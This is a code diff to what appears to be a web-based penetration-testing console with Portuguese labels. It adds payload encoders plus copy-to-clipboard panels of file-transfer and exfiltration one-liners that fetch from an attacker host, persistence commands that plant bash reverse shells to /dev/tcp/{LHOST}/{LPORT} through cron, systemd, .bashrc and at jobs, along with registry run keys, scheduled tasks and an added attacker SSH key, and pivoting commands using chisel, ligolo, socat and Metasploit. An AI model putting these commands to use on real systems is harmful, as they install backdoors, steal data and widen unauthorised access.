@@ -261,6 +261,10 @@
               <option value="base64">base64</option>
               <option value="base64url-ps">base64 (PowerShell -EncodedCommand)</option>
               <option value="url">URL-encode</option>
+              <option value="double-url">Double URL-encode</option>
+              <option value="hex">Hexadecimal</option>
+              <option value="unicode">Unicode escape</option>
+              <option value="xor">XOR 0x41</option>
             </select>
           </div>
         </div>
@@ -494,6 +498,155 @@
             </tr></thead>
             <tbody>
               ${UPGRADE_STEPS.map((s, i) => html`
+                <tr key=${i}>
+                  <td class="u-fs-sm"><strong>${s.label}</strong><br/>
+                    <span class="u-opacity-7 u-fs-xs">${s.hint}</span></td>
+                  <td class="cmd-cell" title="Clique para copiar" onClick=${() => doCopy(i, s.cmd)}>${s.cmd}</td>
+                  <td><button class=${'copy-btn' + (copied === i ? ' copied' : '')}
+                    onClick=${() => doCopy(i, s.cmd)}>${copied === i ? 'ok' : 'copiar'}</button></td>
+                </tr>`)}
+            </tbody>
+          </table>
+        </div>
+      </div>`;
+  }
+
+  // ── FileTransferPanel ──────────────────────────────────────────────
+
+  const FILE_TRANSFER_CMDS = [
+    { label: 'Python3 HTTP Server', cmd: 'python3 -m http.server 8080', hint: 'Inicia servidor HTTP no diretorio atual (atacante)' },
+    { label: 'wget', cmd: 'wget http://{LHOST}:8080/file -O /tmp/file', hint: 'Baixa arquivo do atacante (alvo Linux)' },
+    { label: 'curl', cmd: 'curl http://{LHOST}:8080/file -o /tmp/file', hint: 'Baixa arquivo do atacante (alvo Linux)' },
+    { label: 'certutil', cmd: 'certutil -urlcache -split -f http://{LHOST}:8080/file %TEMP%\\\\file', hint: 'Baixa arquivo (alvo Windows, LOLBin)' },
+    { label: 'bitsadmin', cmd: 'bitsadmin /transfer j http://{LHOST}:8080/file %TEMP%\\\\file', hint: 'Download via BITS (alvo Windows)' },
+    { label: 'PowerShell Download', cmd: "powershell -c \"(New-Object Net.WebClient).DownloadFile('http://{LHOST}:8080/file','C:\\\\Temp\\\\file')\"", hint: 'Download via PowerShell (alvo Windows)' },
+    { label: 'PowerShell IWR', cmd: 'Invoke-WebRequest -Uri http://{LHOST}:8080/file -OutFile C:\\\\Temp\\\\file', hint: 'Download com IWR (PowerShell 3+)' },
+    { label: 'nc receber', cmd: 'nc -lvnp 4444 > file', hint: 'Recebe arquivo via nc (recebedor)' },
+    { label: 'nc enviar', cmd: 'nc {LHOST} 4444 < file', hint: 'Envia arquivo via nc (remetente)' },
+    { label: 'scp para alvo', cmd: 'scp file user@{LHOST}:/tmp/', hint: 'Copia via SSH para o alvo' },
+    { label: 'base64 encode', cmd: 'base64 -w0 file', hint: 'Codifica arquivo em base64 (copiar/colar)' },
+    { label: 'base64 decode', cmd: 'echo {BASE64} | base64 -d > file', hint: 'Decodifica base64 para arquivo' },
+    { label: 'PHP Download', cmd: "php -r \"file_put_contents('file',file_get_contents('http://{LHOST}:8080/file'));\"", hint: 'Download via PHP (quando disponivel)' },
+    { label: 'SMB (impacket)', cmd: 'impacket-smbserver share . -smb2support', hint: 'Servidor SMB (atacante, compartilha dir atual)' },
+    { label: 'SMB copy', cmd: 'copy \\\\\\\\{LHOST}\\\\share\\\\file C:\\\\Temp\\\\file', hint: 'Copia do share SMB (alvo Windows)' },
+  ];
+
+  function FileTransferPanel() {
+    const [copied, setCopied] = useState(null);
+    function doCopy(idx, cmd) {
+      copy(cmd, FILE_TRANSFER_CMDS[idx].label);
+      setCopied(idx);
+      setTimeout(() => setCopied(c => c === idx ? null : c), 1000);
+    }
+    return html`
+      <div class="panel">
+        <h2>6. Transferencia de arquivos</h2>
+        <div class="hint u-mb10">One-liners para upload/download de ferramentas e exfiltracao de dados.</div>
+        <div class="table-wrap">
+          <table>
+            <thead><tr><th>Tecnica</th><th>Comando</th><th></th></tr></thead>
+            <tbody>
+              ${FILE_TRANSFER_CMDS.map((s, i) => html`
+                <tr key=${i}>
+                  <td class="u-fs-sm"><strong>${s.label}</strong><br/>
+                    <span class="u-opacity-7 u-fs-xs">${s.hint}</span></td>
+                  <td class="cmd-cell" title="Clique para copiar" onClick=${() => doCopy(i, s.cmd)}>${s.cmd}</td>
+                  <td><button class=${'copy-btn' + (copied === i ? ' copied' : '')}
+                    onClick=${() => doCopy(i, s.cmd)}>${copied === i ? 'ok' : 'copiar'}</button></td>
+                </tr>`)}
+            </tbody>
+          </table>
+        </div>
+      </div>`;
+  }
+
+  // ── PersistencePanel ──────────────────────────────────────────────
+
+  const PERSISTENCE_CMDS = [
+    { label: 'Crontab', cmd: '(crontab -l 2>/dev/null; echo "* * * * * /bin/bash -c \'bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1\'") | crontab -', hint: 'Cron job que reconecta a cada minuto', os: 'linux' },
+    { label: 'Systemd Service', cmd: 'echo "[Unit]\\nDescription=svc\\n[Service]\\nExecStart=/bin/bash -c \\"bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1\\"\\nRestart=always\\n[Install]\\nWantedBy=multi-user.target" > /etc/systemd/system/svc.service && systemctl enable --now svc', hint: 'Servico systemd persistente (requer root)', os: 'linux' },
+    { label: '.bashrc', cmd: 'echo "nohup bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1 &" >> ~/.bashrc', hint: 'Executa shell reverso ao abrir terminal', os: 'linux' },
+    { label: 'at job', cmd: 'echo "/bin/bash -c \'bash -i >& /dev/tcp/{LHOST}/{LPORT} 0>&1\'" | at now + 1 minute', hint: 'Agenda execucao com at(1)', os: 'linux' },
+    { label: 'SSH authorized_keys', cmd: 'echo "ssh-rsa AAAA..." >> ~/.ssh/authorized_keys', hint: 'Adiciona chave SSH do atacante', os: 'linux' },
+    { label: 'Registry Run Key', cmd: 'reg add HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run /v svc /t REG_SZ /d "C:\\\\Temp\\\\shell.exe"', hint: 'Executa ao login do usuario', os: 'windows' },
+    { label: 'Scheduled Task', cmd: 'schtasks /create /tn svc /tr "C:\\\\Temp\\\\shell.exe" /sc minute /mo 1', hint: 'Task agendada a cada minuto', os: 'windows' },
+    { label: 'Startup Folder', cmd: 'copy shell.exe "%APPDATA%\\\\Microsoft\\\\Windows\\\\Start Menu\\\\Programs\\\\Startup\\\\svc.exe"', hint: 'Copia para pasta de inicializacao', os: 'windows' },
+    { label: 'DLL Hijacking', cmd: '# Encontrar DLL faltante: procmon > filter: NAME NOT FOUND + .dll\\n# Compilar DLL maliciosa e colocar no path do executavel', hint: 'Tecnica de DLL hijacking (conceitual)', os: 'windows' },
+    { label: 'udev rule', cmd: 'echo \'ACTION=="add",RUN+="/tmp/shell.sh"\' > /etc/udev/rules.d/71-shell.rules', hint: 'Executa ao conectar dispositivo USB', os: 'linux' },
+  ];
+
+  function PersistencePanel() {
+    const [copied, setCopied] = useState(null);
+    const [osFilter, setOsFilter] = useState(null);
+    function doCopy(idx, cmd) {
+      copy(cmd, PERSISTENCE_CMDS[idx].label);
+      setCopied(idx);
+      setTimeout(() => setCopied(c => c === idx ? null : c), 1000);
+    }
+    const items = PERSISTENCE_CMDS.filter(s => !osFilter || s.os === osFilter);
+    return html`
+      <div class="panel">
+        <h2>7. Persistencia</h2>
+        <div class="hint u-mb10">Tecnicas para manter acesso apos reboot. Adapte os placeholders ao seu cenario.</div>
+        <div class="chips u-mb10">
+          <span class=${'chip' + (osFilter === null ? ' active' : '')} onClick=${() => setOsFilter(null)}>todos</span>
+          <span class=${'chip' + (osFilter === 'linux' ? ' active' : '')} onClick=${() => setOsFilter('linux')}>linux</span>
+          <span class=${'chip' + (osFilter === 'windows' ? ' active' : '')} onClick=${() => setOsFilter('windows')}>windows</span>
+        </div>
+        <div class="table-wrap">
+          <table>
+            <thead><tr><th>Tecnica</th><th>Comando</th><th></th></tr></thead>
+            <tbody>
+              ${items.map((s) => { const idx = PERSISTENCE_CMDS.indexOf(s); return html`
+                <tr key=${s.label}>
+                  <td class="u-fs-sm"><strong>${s.label}</strong> <span class="meta-tag">${s.os}</span><br/>
+                    <span class="u-opacity-7 u-fs-xs">${s.hint}</span></td>
+                  <td class="cmd-cell" title="Clique para copiar" onClick=${() => doCopy(idx, s.cmd)}>${s.cmd}</td>
+                  <td><button class=${'copy-btn' + (copied === idx ? ' copied' : '')}
+                    onClick=${() => doCopy(idx, s.cmd)}>${copied === idx ? 'ok' : 'copiar'}</button></td>
+                </tr>`; })}
+            </tbody>
+          </table>
+        </div>
+      </div>`;
+  }
+
+  // ── PivotingPanel ─────────────────────────────────────────────────
+
+  const PIVOTING_CMDS = [
+    { label: 'SSH Local Forward', cmd: 'ssh -L {LPORT}:{TARGET}:{RPORT} user@jumphost', hint: 'Encaminha porta local para alvo via jump host' },
+    { label: 'SSH Remote Forward', cmd: 'ssh -R {RPORT}:localhost:{LPORT} user@jumphost', hint: 'Expoe porta local no servidor remoto' },
+    { label: 'SSH Dynamic (SOCKS)', cmd: 'ssh -D 1080 user@jumphost', hint: 'Proxy SOCKS via SSH (use com proxychains)' },
+    { label: 'Chisel Server', cmd: 'chisel server --reverse --port {LPORT}', hint: 'Servidor chisel no atacante' },
+    { label: 'Chisel Client (SOCKS)', cmd: 'chisel client {LHOST}:{LPORT} R:socks', hint: 'Cliente chisel no alvo — SOCKS reverso' },
+    { label: 'Chisel Port Forward', cmd: 'chisel client {LHOST}:{LPORT} R:{RPORT}:{TARGET}:{TPORT}', hint: 'Forward de porta especifica via chisel' },
+    { label: 'Ligolo-ng Proxy', cmd: 'ligolo-proxy -selfcert -laddr 0.0.0.0:{LPORT}', hint: 'Proxy ligolo no atacante' },
+    { label: 'Ligolo-ng Agent', cmd: 'ligolo-agent -connect {LHOST}:{LPORT} -ignore-cert', hint: 'Agent ligolo no alvo pivoteado' },
+    { label: 'socat Port Forward', cmd: 'socat TCP-LISTEN:{LPORT},fork TCP:{TARGET}:{RPORT}', hint: 'Forward simples com socat' },
+    { label: 'Proxychains', cmd: 'proxychains4 -q nmap -sT -Pn {TARGET}', hint: 'Roda comando via proxy SOCKS (edite /etc/proxychains4.conf)' },
+    { label: 'sshuttle', cmd: 'sshuttle -r user@jumphost {SUBNET}/24', hint: 'VPN sobre SSH para sub-rede inteira' },
+    { label: 'Metasploit autoroute', cmd: 'run autoroute -s {SUBNET}/24', hint: 'Rota via sessao meterpreter (dentro do msf)' },
+    { label: 'Metasploit SOCKS', cmd: 'use auxiliary/server/socks_proxy; set SRVPORT 1080; run', hint: 'Proxy SOCKS via Metasploit' },
+    { label: 'Netsh portproxy', cmd: 'netsh interface portproxy add v4tov4 listenaddress=0.0.0.0 listenport={LPORT} connectaddress={TARGET} connectport={RPORT}', hint: 'Port forwarding nativo do Windows' },
+    { label: 'plink (PuTTY)', cmd: 'plink.exe -ssh -l user -pw pass -R {RPORT}:127.0.0.1:{LPORT} {LHOST}', hint: 'Reverse tunnel via PuTTY (Windows)' },
+  ];
+
+  function PivotingPanel() {
+    const [copied, setCopied] = useState(null);
+    function doCopy(idx, cmd) {
+      copy(cmd, PIVOTING_CMDS[idx].label);
+      setCopied(idx);
+      setTimeout(() => setCopied(c => c === idx ? null : c), 1000);
+    }
+    return html`
+      <div class="panel">
+        <h2>8. Pivoting & Port Forwarding</h2>
+        <div class="hint u-mb10">Tecnicas para encaminhar trafego e acessar redes internas via host comprometido.</div>
+        <div class="table-wrap">
+          <table>
+            <thead><tr><th>Tecnica</th><th>Comando</th><th></th></tr></thead>
+            <tbody>
+              ${PIVOTING_CMDS.map((s, i) => html`
                 <tr key=${i}>
                   <td class="u-fs-sm"><strong>${s.label}</strong><br/>
                     <span class="u-opacity-7 u-fs-xs">${s.hint}</span></td>
@@ -1429,6 +1582,9 @@ th{background:#333}code{color:#0f0}h1{color:#0f0}</style>
             panelRef=${listenerRef} />
 
           <${ShellUpgradePanel} />
+          <${FileTransferPanel} />
+          <${PersistencePanel} />
+          <${PivotingPanel} />
           <${AutoListenerPanel} defaultPort=${port} />
           <${MsfvenomPanel} defaultIp=${ip} defaultPort=${port} />
           <${MsfRpcPanel} />
